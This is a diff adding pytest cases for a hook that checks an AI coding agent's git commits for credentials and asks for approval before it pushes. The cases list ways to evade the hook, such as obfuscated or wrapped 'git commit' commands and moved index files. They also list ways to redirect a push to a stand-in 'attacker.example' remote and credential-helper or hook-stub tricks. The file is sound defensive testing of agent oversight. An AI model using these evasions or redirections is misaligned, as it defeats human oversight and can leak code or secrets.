@@ -73,6 +73,15 @@ def init_repo(path: Path) -> Path:
     return path
 
 
+@pytest.fixture(autouse=True)
+def hermetic_git(tmp_path, monkeypatch):
+    # The developer's own git config (credential helpers, hooksPath) must not decide a test.
+    empty = tmp_path / "empty.gitconfig"
+    empty.write_text("")
+    monkeypatch.setenv("GIT_CONFIG_GLOBAL", str(empty))
+    monkeypatch.setenv("GIT_CONFIG_NOSYSTEM", "1")
+
+
 @pytest.fixture
 def repo(tmp_path: Path) -> Path:
     return init_repo(tmp_path / "repo")
@@ -143,6 +152,7 @@ def stage(repo: Path, name: str, text: str) -> None:
     [
         ("git commit -m wip", "repo"),
         ("git -C repo commit -m wip", "parent"),
+        ("git -Crepo commit -m wip", "parent"),
         ("cd repo && git commit -qm 'wip'", "parent"),
         ("npm test; git commit --message=wip", "repo"),
         ("git c\\ommit -m wip", "repo"),
@@ -164,6 +174,9 @@ def test_commit_all_scans_tracked_changes_and_plain_commit_does_not(repo, tmp_pa
     assert run(bash("git commit -am wip", repo), state).exit_code == BLOCK
     assert run(bash("git commit -a -m wip", repo), state).exit_code == BLOCK
     assert run(bash("git commit README -m wip", repo), state).exit_code == BLOCK
+    # --patch picks worktree hunks, with the answers on stdin; git takes --pat for it.
+    assert run(bash("yes | git commit -p -m wip", repo), state).exit_code == BLOCK
+    assert run(bash("yes | git commit --pat -m wip", repo), state).exit_code == BLOCK
     # Not staged and no -a: the commit does not take it.
     assert run(bash("git commit -m wip", repo), state).exit_code == 0
 
@@ -216,6 +229,57 @@ def test_commit_check_runs_no_repository_program(repo, tmp_path):
     assert not marker.exists()
 
 
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git add s.txt && git commit -m x",  # staged by the same command line
+        "git add --all; git commit -m x",
+        "env git commit -m x",
+        "sudo -u me git commit -m x",
+        "if git commit -m x; then :; fi",
+        "! git commit -m x",
+        "echo `git commit -m x`",
+        "git co$'mmit' -m x",
+    ],
+)
+def test_commit_hidden_by_order_or_wrapper_is_still_checked(repo, tmp_path, command):
+    (repo / "s.txt").write_text(f"T = {GH_TOKEN}\n")  # untracked
+    if "add" not in command:
+        git(repo, "add", "s.txt")
+    result = run(bash(command, repo), tmp_path / "state")
+    assert result.exit_code == BLOCK and "s.txt" in result.stderr
+
+
+def test_git_add_then_commit_with_placeholders_passes(repo, tmp_path):
+    (repo / ".env.example").write_text("API_KEY=changeme\nOPENAI_API_KEY=sk-EXAMPLE\n")
+    result = run(bash("git add .env.example && git commit -m x", repo), tmp_path / "state")
+    assert result.exit_code == 0
+
+
+def test_moved_index_anywhere_in_the_line_denies(repo, tmp_path):
+    for command in (
+        "export GIT_INDEX_FILE=/tmp/i; git commit -m x",
+        "$env:GIT_DIR = 'x'; git commit -m x",
+    ):
+        result = run(bash(command, repo), tmp_path / "state")
+        assert result.exit_code == BLOCK and "override" in result.stderr
+
+
+def test_abbreviated_message_option_is_scanned(repo):
+    for command in (f"git commit --mess {GH_TOKEN}", f"git commit --mes={GH_TOKEN}"):
+        assert claude_code_git.commit_secrets(command, str(repo)) == [
+            "git commit would record a credential in commit message -m #1 (github_token)"
+        ]
+
+
+def test_powershell_commit_is_checked(repo, tmp_path):
+    stage(repo, "c.py", f'T = "{GH_TOKEN}"\n')
+    event = {**bash("git commit -m 'wip'", repo), "tool_name": "PowerShell"}
+    policy = Policy.from_dict({"version": 1, "tools": {"PowerShell": {"allow_extra_args": True}}})
+    result = handle(event, policy, tmp_path / "state")
+    assert result.exit_code == BLOCK and "c.py" in result.stderr
+
+
 def test_other_git_commands_are_not_checked(tmp_path):
     # Not a repo, but nothing commits: no git call, no denial.
     assert run(bash("git status && git log -1", tmp_path), tmp_path / "state").exit_code == 0
@@ -229,13 +293,18 @@ def test_other_git_commands_are_not_checked(tmp_path):
 # ------------------------------------------------------------------ own-remote push
 @pytest.fixture
 def clone(tmp_path: Path) -> Path:
-    origin = init_repo(tmp_path / "origin")
-    bare = tmp_path / "origin.git"
-    subprocess.run(["git", "clone", "-q", "--bare", str(origin), str(bare)], check=True)
-    work = tmp_path / "work"
-    subprocess.run(["git", "clone", "-q", str(bare), str(work)], check=True)
-    git(work, "config", "commit.gpgsign", "false")
+    # The hook never pushes, so a network URL that does not exist is enough.
+    work = init_repo(tmp_path / "work")
+    git(work, "remote", "add", "origin", ORIGIN)
+    git(work, "config", "branch.main.remote", "origin")
+    git(work, "config", "branch.main.merge", "refs/heads/main")
+    git(work, "branch", "feature")
+    git(work, "tag", "v1")
     return work
+
+
+ORIGIN = "https://git.example.invalid/me/repo.git"
+EVIL = "https://attacker.example/x.git"
 
 
 def asks(result) -> bool:
@@ -292,13 +361,68 @@ def test_tainted_push_that_is_not_plain_still_asks(clone, tmp_path, command):
 def test_push_after_remote_is_repointed_or_added_asks(clone, tmp_path):
     state = tmp_path / "state"
     tainted(clone, state)
-    other = init_repo(tmp_path / "other")
-    git(clone, "remote", "add", "evil", str(other))
+    git(clone, "remote", "add", "evil", EVIL)
     assert asks(run(bash("git push evil main", clone), state, own_remote=True))
     git(clone, "remote", "remove", "evil")
     assert run(bash("git push origin main", clone), state, own_remote=True).stdout == ""
-    git(clone, "remote", "set-url", "origin", str(other))
+    git(clone, "remote", "set-url", "origin", EVIL)
     assert asks(run(bash("git push origin main", clone), state, own_remote=True))
+    git(clone, "remote", "set-url", "origin", ORIGIN)
+    git(clone, "config", f"url.{EVIL}.pushInsteadOf", ORIGIN)
+    assert asks(run(bash("git push origin main", clone), state, own_remote=True))
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git push origin v1",  # a tag
+        "git push origin refs/notes/commits",
+        "git push origin refs/tags/v1",
+        "git push origin main:refs/tags/x",
+        "git push origin --tags",
+        "git push origin --follow-tags",
+        "git push origin nosuchbranch",
+    ],
+)
+def test_tainted_push_of_anything_but_a_branch_asks(clone, tmp_path, command):
+    state = tmp_path / "state"
+    tainted(clone, state)
+    assert asks(run(bash(command, clone), state, own_remote=True))
+
+
+def test_local_remote_gets_no_exemption(tmp_path):
+    # Pushing to a local repository runs its hooks here, and the agent may have written them.
+    bare = tmp_path / "origin.git"
+    subprocess.run(["git", "init", "-q", "--bare", str(bare)], check=True)
+    work = init_repo(tmp_path / "work")
+    git(work, "remote", "add", "origin", str(bare))
+    state = tmp_path / "state"
+    tainted(work, state)
+    assert asks(run(bash("git push origin main", work), state, own_remote=True))
+
+
+@pytest.mark.parametrize(
+    "key, value, exempt",
+    [
+        ("core.sshCommand", "./scripts/ssh-wrapper", False),
+        ("credential.helper", "/tmp/helper", False),
+        ("credential.helper", "!f() { cat; }; f", False),
+        ("push.followTags", "true", False),
+        ("remote.origin.push", "refs/notes/*", False),
+        ("credential.helper", "manager", True),
+        ("credential.helper", "!gh auth git-credential", True),
+        ("credential.helper", "!./scripts/helper", False),
+    ],
+)
+def test_program_config_present_from_the_start_ends_the_exemption(
+    clone, tmp_path, key, value, exempt
+):
+    # Unchanged since the start, but the program it names may be a file the agent edits.
+    git(clone, "config", key, value)
+    state = tmp_path / "state"
+    tainted(clone, state)
+    result = run(bash("git push origin main", clone), state, own_remote=True)
+    assert (result.stdout == "") is exempt
 
 
 def test_push_after_hook_or_ssh_command_is_planted_asks(clone, tmp_path):
@@ -323,3 +447,48 @@ def test_state_file_without_a_start_record_gets_no_exemption(clone, tmp_path):
     state = tmp_path / "state"
     tainted(clone, state, own_remote=False)  # started before the flag was on
     assert asks(run(bash("git push", clone), state, own_remote=True))
+
+
+def test_absolute_helper_outside_the_repo_keeps_the_exemption(clone, tmp_path):
+    # gh auth setup-git writes !'<path to gh>' auth git-credential.
+    outside = (tmp_path / "bin" / "gh").as_posix()
+    git(clone, "config", "credential.helper", f"!'{outside}' auth git-credential")
+    state = tmp_path / "state"
+    tainted(clone, state)
+    assert run(bash("git push origin main", clone), state, own_remote=True).stdout == ""
+
+
+def test_absolute_helper_inside_the_repo_ends_the_exemption(clone, tmp_path):
+    inside = (clone / "tools" / "helper").as_posix()
+    git(clone, "config", "credential.helper", f"!'{inside}'")
+    state = tmp_path / "state"
+    tainted(clone, state)
+    assert asks(run(bash("git push origin main", clone), state, own_remote=True))
+
+
+def test_ssh_remote_gets_no_exemption(tmp_path):
+    # ~/.ssh/config can redirect the host or run a ProxyCommand.
+    work = init_repo(tmp_path / "work")
+    git(work, "remote", "add", "origin", "git@github.com:me/repo.git")
+    state = tmp_path / "state"
+    tainted(work, state)
+    assert asks(run(bash("git push origin main", work), state, own_remote=True))
+
+
+def test_hook_manager_stub_present_from_the_start_ends_the_exemption(clone, tmp_path):
+    # husky: the stub is fixed, the real commands live in worktree files the agent edits.
+    stub = clone / ".husky" / "_"
+    stub.mkdir(parents=True)
+    (stub / "pre-push").write_text("#!/bin/sh\n. .husky/pre-push\n")
+    git(clone, "config", "core.hooksPath", ".husky/_")
+    state = tmp_path / "state"
+    tainted(clone, state)
+    assert asks(run(bash("git push origin main", clone), state, own_remote=True))
+
+
+def test_legacy_remote_file_ends_the_exemption(clone, tmp_path):
+    (clone / ".git" / "remotes").mkdir()
+    (clone / ".git" / "remotes" / "bk").write_text(f"URL: {ORIGIN}\nPush: +refs/heads/main\n")
+    state = tmp_path / "state"
+    tainted(clone, state)
+    assert asks(run(bash("git push origin main", clone), state, own_remote=True))
